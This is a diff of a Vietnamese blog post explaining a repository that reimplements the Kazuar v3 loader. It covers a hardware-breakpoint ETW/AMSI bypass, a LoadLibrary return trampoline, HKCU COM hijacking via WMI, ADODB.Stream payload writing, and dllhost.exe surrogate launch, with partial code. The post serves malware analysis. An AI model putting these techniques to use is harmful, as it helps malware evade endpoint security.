@@ -68,6 +68,10 @@ if (te.th32OwnerProcessID == dwPid && te.th32ThreadID != dwTid) {
 }
 ```
 
+**Giải thích theo cụm (`src/thread_suspend.c`):**
+* **Cụm 1 (Snapshot & Lọc `PID`/`TID`)**: `CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0)` buộc phải truyền `0` vì Windows không lọc thread theo `PID` lúc tạo snapshot. Vòng lặp kiểm tra `te.th32OwnerProcessID == dwPid` để giữ lại các `thread` thuộc `hpbprndi.exe` và `te.th32ThreadID != dwTid` để tránh tự đóng băng chính `thread` đang chạy `DllMain`.
+* **Cụm 2 (Lưu `handle` & Khôi phục)**: Mỗi `thread` được mở với quyền `THREAD_SUSPEND_RESUME` rồi `SuspendThread()`. Các `handle` hợp lệ được lưu vào mảng `g_SuspendedThreads` để `ResumeOtherThreads()` gọi `ResumeThread()` ở cuối `DllMain`.
+
 ### 2\. POC #1: Patchless ETW & AMSI Bypass (`src/evasion_etw_amsi.c`)
 
 Tại sao Kazuar v3 lại cần vô hiệu hóa ETW và AMSI ngay ở Stage 1? Bởi vì ở các bước sau, Stage 1 sẽ thao tác liên tục với WMI, `ADODB.Stream`, và cuối cùng là nạp một `.NET Assembly` (`jtjdypzmb.yqg`) vào CLR. Cả CLR (từ .NET 4.8 trở đi) lẫn nhiều sensor của EDR đều gửi sự kiện qua [[ETW::Event Tracing for Windows, hệ thống ghi nhật ký sự kiện nhân và user-mode của Windows]] và gửi buffer assembly qua [[AMSI::Antimalware Scan Interface, giao diện chuẩn cho phép ứng dụng gửi buffer/script cho phần mềm bảo mật quét]].
@@ -76,11 +80,11 @@ Tại sao Kazuar v3 lại cần vô hiệu hóa ETW và AMSI ngay ở Stage 1? B
 
 Cách truyền thống để vô hiệu hóa ETW và AMSI là mở quyền ghi lên vùng nhớ `.text` của `ntdll.dll` và `amsi.dll`, rồi chép đè lệnh `RET` (`0xC3`) vào đầu hàm `NtTraceControl` hoặc `AmsiScanBuffer`. Nhược điểm lớn của cách này là làm thay đổi mã máy gốc trên RAM, rất dễ bị các cơ chế kiểm tra toàn vẹn bộ nhớ phát hiện. Thay vào đó, `SetupPatchlessBypass()` cài đặt một cơ chế "không cần sửa code" (**patchless**) bằng cách tận dụng chính tính năng debug tích hợp sẵn trong phần cứng CPU x64 kết hợp với [[VEH::Vectored Exception Handler, cơ chế xử lý ngoại lệ cấp process chạy trước SEH]].
 
-Hãy hình dung **Hardware Breakpoint** giống như việc đặt một cảm biến hồng ngoại vô hình ngay tại cửa ra vào của hai hàm `NtTraceControl` và `AmsiScanBuffer` mà không hề đụng vào cánh cửa. Đầu tiên, code gọi `AddVectoredExceptionHandler(1, VehHandler)` để đăng ký `VehHandler` làm người xử lý ngoại lệ ưu tiên số 1, chạy trước mọi [[SEH::Structured Exception Handler, cơ chế xử lý ngoại lệ gắn theo từng thread/stack frame]] thông thường. Tiếp theo, sau khi lấy địa chỉ hai hàm mục tiêu, code gọi `GetThreadContext` với cờ `CONTEXT_DEBUG_REGISTERS` để đọc bộ thanh ghi debug của `thread` hiện tại, ghi địa chỉ `NtTraceControl` vào `Dr0` (kích hoạt bằng bit `0x1` trên `Dr7`) và `AmsiScanBuffer` vào `Dr1` (kích hoạt bằng bit `0x4` trên `Dr7`). Điểm tinh tế ở đây là thay vì gọi `SetThreadContext` (một API user-mode thường bị EDR theo dõi chặt), loader gọi thẳng native API `NtContinue(&ctx, FALSE)` để ép CPU nạp ngay trạng thái thanh ghi mới.
+Cơ chế **Hardware Breakpoint** hoạt động ở tầng phần cứng CPU x64 thông qua các thanh ghi debug (`Dr0`..`Dr3` lưu địa chỉ mục tiêu, `Dr7` bật/tắt điều kiện kích hoạt). Đầu tiên, code gọi `AddVectoredExceptionHandler(1, VehHandler)` để đăng ký `VehHandler` làm trình xử lý ngoại lệ ưu tiên số 1, chạy trước mọi [[SEH::Structured Exception Handler, cơ chế xử lý ngoại lệ gắn theo từng thread/stack frame]] thông thường. Tiếp theo, sau khi lấy địa chỉ hai hàm mục tiêu, code gọi `GetThreadContext` với cờ `CONTEXT_DEBUG_REGISTERS` để đọc bộ thanh ghi debug của `thread` hiện tại, ghi địa chỉ `NtTraceControl` vào `Dr0` (kích hoạt bằng bit `0x1` trên `Dr7`) và `AmsiScanBuffer` vào `Dr1` (kích hoạt bằng bit `0x4` trên `Dr7`). Thay vì gọi `SetThreadContext` (một API user-mode thường bị EDR theo dõi chặt), loader gọi thẳng native API `NtContinue(&ctx, FALSE)` để CPU nạp ngay trạng thái thanh ghi mới.
 
 Ngay khi bất kỳ đoạn code nào trong `process` gọi tới `NtTraceControl` hoặc `AmsiScanBuffer`, phần cứng CPU phát hiện `RIP` chạm đúng địa chỉ trong `Dr0`/`Dr1` và lập tức phát sinh ngoại lệ `EXCEPTION_SINGLE_STEP`, chuyển quyền điều khiển về `VehHandler` trước khi lệnh đầu tiên của hàm kịp thực thi. Tại đây, `VehHandler` chỉ việc giả lập một lệnh `RET` ngay trên cấu trúc `CONTEXT`: đọc `return address` nằm ở đỉnh [[stack::vùng nhớ ngăn xếp lưu trữ return address và tham số truyền vào hàm]] gán thẳng vào `ctx->Rip` và cộng `ctx->Rsp += 8`. Riêng với `AmsiScanBuffer`, theo quy ước `x64 fastcall`, 4 tham số đầu nằm trong `RCX`, `RDX`, `R8`, `R9`, tham số thứ 5 nằm ở `[RSP + 40]`, nên con trỏ kết quả `AMSI_RESULT* pResult` (tham số thứ 6) nằm ở `[RSP + 48]` (sau `8` bytes return address + `32` bytes [[shadow space::vùng 32 bytes trống trên stack mà caller phải cấp phát trước khi gọi hàm theo quy ước x64 fastcall]] + `8` bytes arg5). `VehHandler` ghi `*pResult = 0` (`AMSI_RESULT_CLEAN`) và đặt `ctx->Rax = S_OK`, khiến hàm gọi tin rằng quá trình quét đã diễn ra thành công và dữ liệu hoàn toàn sạch.
 
-<img src="/assets/images/blogs/kazuar/img_06.png" alt="x64 Stack & Debug Registers: Patchless ETW/AMSI Spoofing" style="width: 100%;" />
+<img src="/assets/images/blogs/kazuar/img_06.png" alt="x64 Stack &amp; Debug Registers: Patchless ETW/AMSI Spoofing" style="width: 100%;">
 
 ```c
 // src/evasion_etw_amsi.c: VehHandler xử lý ngoại lệ EXCEPTION_SINGLE_STEP từ Dr0/Dr1
@@ -122,6 +126,11 @@ PFN_NtContinue pfnNtContinue = (PFN_NtContinue)GetProcAddress(hNtDll, "NtContinu
 pfnNtContinue(&ctx, FALSE); // Áp dụng CONTEXT ngay lập tức không qua SetThreadContext
 ```
 
+**Tóm tắt luồng code (`src/evasion_etw_amsi.c`):** (1) Đăng ký `VehHandler` và nạp `Dr0`/`Dr1`/`Dr7` qua `NtContinue` -> (2) Khi CPU chạm `Dr0`/`Dr1`, `VehHandler` bắt `EXCEPTION_SINGLE_STEP` và giả lập `RET` sạch.
+
+* **Cụm 1 (Thiết lập `CONTEXT` & kích hoạt `Dr0`/`Dr1`)**: `AddVectoredExceptionHandler(1, ...)` đặt `VehHandler` lên đầu chuỗi ngoại lệ. Trên thanh ghi `Dr7`, bit `0x1` bật local breakpoint cho `Dr0` (`NtTraceControl`) và bit `0x4` bật local breakpoint cho `Dr1` (`AmsiScanBuffer`). Hàm `NtContinue(&ctx, FALSE)` ghi thẳng `CONTEXT` mới vào CPU mà không đi qua `SetThreadContext`.
+* **Cụm 2 (Giả lập `RET` trong `VehHandler`)**: Với cả hai hàm, cặp lệnh `ctx->Rip = *(ULONG_PTR*)ctx->Rsp; ctx->Rsp += 8;` thực hiện đúng thao tác của lệnh `RET` (đọc `return address` ở đỉnh `stack` gán vào `RIP`, rồi pop 8 bytes khỏi `RSP`). Riêng `AmsiScanBuffer` cần thêm bước ghi `*pResult = 0` (`AMSI_RESULT_CLEAN`) tại `ctx->Rsp + 48` (vì trên x64 `8B ret + 32B shadow space + 8B arg5 = 48`) và đặt `ctx->Rax = S_OK`.
+
 ### 3\. POC #2: LoadLibrary Control Flow Redirection (`Qtupnngh` -> `src/control_flow.c` + `src/target.asm`)
 
 Trong bài gốc, `Qtupnngh` được gọi hai lần: lần 1 (cùng `Iotnj` và `Waoqmz`) để cài đặt chuyển hướng, và lần 2 để thực thi payload sau khi `LoadLibraryA` thoát khỏi `Loader Lock`. Repo cài đặt cơ chế này thông qua sự phối hợp giữa `src/control_flow.c` và `src/target.asm`.
@@ -134,7 +143,7 @@ Bài toán khó nhất của Stage 1 là: làm sao chạy toàn bộ payload **s
 
 Đến **Pha B (sau khi** `DllMain` **trả về** `TRUE`**)**, Windows Loader hoàn tất việc nạp DLL, nhả `Loader Lock`, và thực hiện lệnh `RET` cuối cùng của `LoadLibrary()`. Thay vì tiếp tục chạy bình thường trong `hpbprndi.exe`, CPU chạy trúng 13 bytes `trampoline` và nhảy thẳng vào `target_address` trong `target.asm`. Việc đầu tiên mà `target_address` làm là gọi `UnhookAtAddress()` để ghi trả 13 bytes gốc, đảm bảo đoạn hook chỉ tồn tại đúng một tích tắc rồi biến mất khỏi RAM. Ngay sau đó, nó gọi `MainRedirectTargetFunction()` để chạy toàn bộ `ExecuteStage1Payload()` bên ngoài `Loader Lock`, rồi mới khôi phục các thanh ghi và ghi `g_pReturnLoadLibrary` đè lên `[rsp+8h]` để `ret` về đúng lệnh gốc của `hpbprndi.exe` như chưa từng có chuyện gì xảy ra.
 
-<img src="/assets/images/blogs/kazuar/img_07.png" alt="Memory & Stack Layout: 13-Byte Trampoline & Clean Return" style="width: 100%;" />
+<img src="/assets/images/blogs/kazuar/img_07.png" alt="Memory &amp; Stack Layout: 13-Byte Trampoline &amp; Clean Return" style="width: 100%;">
 
 ```c
 // src/control_flow.c: Stack walk tìm return address của LoadLibrary* và ghi 13B trampoline
@@ -200,6 +209,12 @@ target_address:
 TargetFunction ENDP
 ```
 
+**Tóm tắt luồng code (`src/control_flow.c` + `src/target.asm`):** (1) Tự định vị nhãn `target_address` trong `.text` -> (2) `StackWalk64` tìm `return address` của `LoadLibrary*` và ghi 13-byte `trampoline` -> (3) Khi `LoadLibrary` `RET`, `target.asm` tự gỡ hook, chạy Stage 1, rồi trả về đúng caller.
+
+* **Cụm 1 (Định vị `target_address` bất chấp ASLR)**: Ở lần gọi đầu từ `DllMain`, `g_lpSavedBytes == 0` nên `TargetFunction` rẽ sang `get_near_target_address`. Cặp lệnh `call next_instr; pop rax` đọc địa chỉ runtime trong `.text` lưu vào `g_pNearTargetAddress`, làm mốc để `SearchTargetAddress()` quét tìm signature `0x50 0x56` (`PUSH RAX; PUSH RSI`) của `target_address`.
+* **Cụm 2 (Truy vết stack & ghi 13-byte `trampoline`)**: `StackWalk64` kết hợp `SymFromAddr` duyệt ngược call stack cho đến khi gặp `LoadLibraryA/W/ExA/ExW` và lấy `sf.AddrReturn.Offset`. `HookAtAddress` mở quyền `PAGE_EXECUTE_READWRITE` rồi ghi `0x49 0xBA <8B addr> 0x41 0xFF 0xD2` (`MOV R10, imm64; CALL R10`), dùng thanh ghi tạm `R10` để không ghi đè tham số hàm.
+* **Cụm 3 (Gỡ hook & trả về caller trong `target.asm`)**: Khi `LoadLibrary` `RET` vào `target_address`, code gọi ngay `UnhookAtAddress` hoàn trả 13 bytes gốc, chạy `MainRedirectTargetFunction()`, rồi ghi `g_pReturnLoadLibrary` vào `[rsp+8h]` trước khi `POP RAX; RET` để `hpbprndi.exe` chạy tiếp bình thường.
+
 ---
 
 ## Stage 1 Core COM Payload Chain (`ExecuteStage1Payload`)
@@ -240,6 +255,11 @@ BCryptDecrypt(hKey, pEncrypted, cbFile, NULL, ivCopy, 16, *ppDecrypted,
               cbPlaintext, pcbDecrypted, BCRYPT_BLOCK_PADDING);
 ```
 
+**Tóm tắt luồng code (`src/decrypt_payload.c`):** (1) Băm seed để suy xuất Key & IV -> (2) Cấu hình AES-256-CBC và giải mã 2 pha qua Windows CNG.
+
+* **Cụm 1 (Key Derivation bằng `SHA-256` và `MD5`)**: Hai khối `BCryptOpenAlgorithmProvider` đầu tiên lần lượt băm chuỗi seed `"2337973361"` ra 32 bytes AES-256 key (`SHA-256`) và 16 bytes IV (`MD5`), loại bỏ hoàn toàn phụ thuộc thư viện ngoài.
+* **Cụm 2 (Giải mã 2 pha với `BCryptDecrypt`)**: Sau khi đặt `BCRYPT_CHAIN_MODE_CBC`, `BCryptDecrypt` được gọi 2 lần: lần 1 truyền `pbOutput = NULL` để lấy kích thước `cbPlaintext` cần cấp phát trên heap, trước lần 2 phải nạp lại `ivCopy` vì chế độ CBC làm thay đổi buffer IV trong quá trình giải mã.
+
 ### Step B: Replicating `ADODB.Stream` via WMI 64-bit (`src/wmi_registry.c`)
 
 Bình thường, COM class `ADODB.Stream` (`{00000566-0000-0010-8000-00AA006D2EA4}`) chỉ được đăng ký ở hive hệ thống `HKEY_CLASSES_ROOT` (`HKLM`), hoàn toàn không có trong `HKEY_CURRENT_USER` (`HKCU`). Tuy nhiên, Windows COM lại có quy tắc luôn tìm kiếm cấu hình trong `HKCU` trước rồi mới tới `HKLM`. Tận dụng đặc điểm này, Kazuar v3 chủ động nhân bản đăng ký `ADODB.Stream` sang `HKCU\Software\Classes\CLSID` để quá trình khởi tạo đối tượng ở bước sau không chạm vào các khóa hệ thống thường bị EDR canh gác.
@@ -264,6 +284,11 @@ WmiCreateKey(pSvc, HKCU, L"Software\\Classes\\CLSID\\{00000566-0000-0010-8000-00
 WmiSetStringValue(pSvc, HKCU, wszInproc, L"", L"msado15.dll");
 WmiSetStringValue(pSvc, HKCU, wszInproc, L"ThreadingModel", L"Both");
 ```
+
+**Tóm tắt luồng code (`src/wmi_registry.c`):** (1) Tạo context WMI 64-bit và cấp quyền impersonate -> (2) Gọi `StdRegProv` ghi khóa vào `HKCU`.
+
+* **Cụm 1 (Ép kiến trúc 64-bit & cấu hình bảo mật proxy)**: `CLSID_WbemContext` gán `__ProviderArchitecture = 64` và `__RequiredArchitecture = 64` để buộc WMI dùng provider 64-bit thật, tránh `Wow6432Node`. Sau đó, `CoSetProxyBlanket` với `RPC_C_IMP_LEVEL_IMPERSONATE` cấp quyền cho `wmiprvse.exe` thay mặt user hiện tại ghi vào `HKCU` (nếu thiếu sẽ lỗi `ACCESS_DENIED`).
+* **Cụm 2 (Ghi Registry qua `StdRegProv`)**: `WmiCreateKey` và `WmiSetStringValue` gọi `ExecMethod` với `hDefKey = 0x80000001` (`HKCU`), giúp toàn bộ hành vi ghi Registry trên telemetry xuất phát từ `wmiprvse.exe`.
 
 <img src="/assets/images/blogs/kazuar/ref_com_adodb_stream_replication.png" alt="WMI ADODB.Stream Registration Replication HKCR to HKCU (r136a1.dev)" style="width: 100%;">
 
@@ -294,13 +319,17 @@ vFolder.pdispVal->lpVtbl->GetIDsOfNames(vFolder.pdispVal, &IID_NULL, &szMember, 
 vFolder.pdispVal->lpVtbl->Invoke(vFolder.pdispVal, dispid, &IID_NULL, LOCALE_USER_DEFAULT, DISPATCH_METHOD, &p, NULL, NULL, NULL);
 ```
 
+**Giải thích theo cụm (`src/com_folder.c`):**
+* **Cụm 1 (Kết nối out-of-process qua `CLSCTX_LOCAL_SERVER`)**: `CoCreateInstance` khởi tạo `CLSID_ShellWindows` với cờ `CLSCTX_LOCAL_SERVER`, trả về một `proxy` giao tiếp qua `LRPC` sang `explorer.exe`.
+* **Cụm 2 (Duyệt chuỗi `IDispatch` & gọi `NewFolder`)**: Vì dùng late binding, hàm `DispatchGet` lần lượt gọi `GetIDsOfNames` để lấy `DISPID` rồi gọi `Invoke` qua chuỗi `Item(0) -> Document -> Application -> NameSpace -> NewFolder`. Các chuỗi đường dẫn được cấp phát dạng `BSTR` (`SysAllocString`) để COM marshal sang `explorer.exe`.
+
 ### Step D: Writing Payload via `ADODB.Stream` (`src/adodb_stream.c`)
 
 Sau khi đã có đăng ký `ADODB.Stream` trong `HKCU` và thư mục đích do `explorer.exe` tạo ra, Kazuar v3 cần ghi file `.NET` assembly `jtjdypzmb.yqg` xuống đĩa nhưng lại muốn tránh xa các API file I/O quen thuộc như `CreateFileW` hay `WriteFile` (vốn luôn nằm trong tầm ngắm hook của EDR). Giải pháp của nó là khởi tạo đối tượng COM `ADODB.Stream` (`{00000566-0000-0010-8000-00AA006D2EA4}`) và điều khiển nó qua interface [[IDispatch::interface COM cho phép gọi phương thức và truy cập thuộc tính động theo tên thông qua GetIDsOfNames và Invoke]].
 
 Trong `WriteFileViaADODB()`, code lần lượt cấu hình thuộc tính `Type = 1` (`adTypeBinary`, báo cho stream biết dữ liệu sắp ghi là byte nhị phân thô) và `Mode = 3` (`adModeReadWrite`), rồi gọi `Open()` để mở vùng đệm trong bộ nhớ. Tiếp theo, vì `IDispatch::Invoke` không nhận trực tiếp con trỏ mảng byte C thông thường, dữ liệu payload phải được đóng gói vào một [[SAFEARRAY::cấu trúc mảng an toàn của COM/OLE chứa metadata kích thước và kiểu phần tử để truyền qua boundary của IDispatch]] (`VT_UI1`) bọc bên trong kiểu [[VARIANT::kiểu dữ liệu vạn năng trong COM (union kèm trường vt) có thể chứa số nguyên, chuỗi BSTR, con trỏ object hoặc SAFEARRAY]] rồi truyền vào phương thức `Write()`. Cuối cùng, lời gọi `SaveToFile(..., 2)` (`adSaveCreateOverWrite = 2`) và `Close()` sẽ tự động đẩy toàn bộ payload xuống file `C:\ProgramData\WindowsSupport\Packages\Drivers\jtjdypzmb.yqg` thông qua cơ chế nội bộ của `msado15.dll`.
 
-<img src="/assets/images/blogs/kazuar/img_08.png" alt="Structs & Registry Layout: WMI 64-bit, HKCU & SAFEARRAY" style="width: 100%;" />
+<img src="/assets/images/blogs/kazuar/img_08.png" alt="Structs &amp; Registry Layout: WMI 64-bit, HKCU &amp; SAFEARRAY" style="width: 100%;">
 
 ```c
 // src/adodb_stream.c: Ghi payload nhị phân qua ADODB.Stream thay cho CreateFileW/WriteFile
@@ -327,6 +356,11 @@ args[0].vt = VT_I4;   args[0].lVal = 2;
 params = (DISPPARAMS){ args, NULL, 2, 0 };
 pStream->lpVtbl->Invoke(pStream, dispidSave, &IID_NULL, LOCALE_USER_DEFAULT, DISPATCH_METHOD, &params, NULL, NULL, NULL);
 ```
+
+**Tóm tắt luồng code (`src/adodb_stream.c`):** (1) Cấu hình stream nhị phân -> (2) Đóng gói byte vào `SAFEARRAY` và ghi vào stream -> (3) Gọi `SaveToFile` xuất xuống đĩa.
+
+* **Cụm 1 (Đóng gói payload vào `SAFEARRAY` + `VARIANT`)**: Do `IDispatch::Invoke` chỉ nhận kiểu OLE Automation, `SafeArrayCreate(VT_UI1, 1, &bound)` tạo mảng 1 chiều chứa byte thô, khóa vùng nhớ bằng `SafeArrayAccessData` để `memcpy` payload vào rồi bọc thành `VARIANT` (`VT_ARRAY | VT_UI1`) truyền cho `Write()`.
+* **Cụm 2 (Lưu file với tham số đảo ngược)**: Khi gọi `SaveToFile(path, 2)`, mảng `args` trong `DISPPARAMS.rgvarg` đặt `args[1]` là đường dẫn và `args[0]` là cờ `2` (`adSaveCreateOverWrite`) vì COM Automation quy định tham số truyền vào `Invoke` phải xếp ngược từ phải sang trái.
 
 <img src="/assets/images/blogs/kazuar/ref_com_file_creation.png" alt="ADODB.Stream File Creation (r136a1.dev)" style="width: 100%;">
 
@@ -360,6 +394,10 @@ for (int i = 0; i < 3; i++) {
     if (SUCCEEDED(hr) && pUnk) pUnk->lpVtbl->Release(pUnk);
 }
 ```
+
+**Giải thích theo cụm (`src/wmi_registry.c` + `src/com_activate.c`):**
+* **Cụm 1 (Đăng ký COM-callable .NET assembly qua WMI)**: `RegisterCOMClass` ghi khóa `InprocServer32` trỏ về `mscoree.dll` kèm `CodeBase` (`jtjdypzmb.yqg`) và `RuntimeVersion = v4.0.30319`, tạo cấu trúc tương đương `Regasm.exe` dưới danh nghĩa `wmiprvse.exe`.
+* **Cụm 2 (Kích hoạt COM Surrogate `dllhost.exe`)**: Vòng lặp trong `ActivateCOMClasses` chuyển đổi 3 GUID (`KERNEL`, `BRIDGE`, `WORKER` trong mẫu gốc) thành `CLSID` và gọi `CoCreateInstance` với `CLSCTX_LOCAL_SERVER`, buộc Windows khởi chạy `dllhost.exe` để nạp .NET CLR chạy Stage 2 tách biệt khỏi `hpbprndi.exe`.
 
 <img src="/assets/images/blogs/kazuar/ref_com_surrogates.png" alt="COM Surrogate Execution via dllhost.exe (r136a1.dev)" style="width: 85%;">
 
@@ -457,4 +495,5 @@ python build.py --all
 ## Conclusion
 
 Bằng cách ghép nối 3 POC evasion (`PatchlessEtwAndAmsiBypass`, `LoadLibraryControlFlowRedirection`, `ShellWindowComFolderCreate`) với toàn bộ chuỗi payload Stage 1 (`decrypt_payload.c`, `wmi_registry.c`, `adodb_stream.c`, `com_activate.c`), repo này cài đặt đầy đủ bức tranh kỹ thuật của Kazuar v3 Loader như bài phân tích trên `r136a1.dev`: ẩn mình khỏi `Loader Lock` bằng stack walk + 13-byte trampoline, né memory integrity check bằng `Dr0`/`Dr1` + `NtContinue`, và phân tán dấu vết Registry/Filesystem/Execution sang `wmiprvse.exe`, `explorer.exe`, và `dllhost.exe`.
+
 
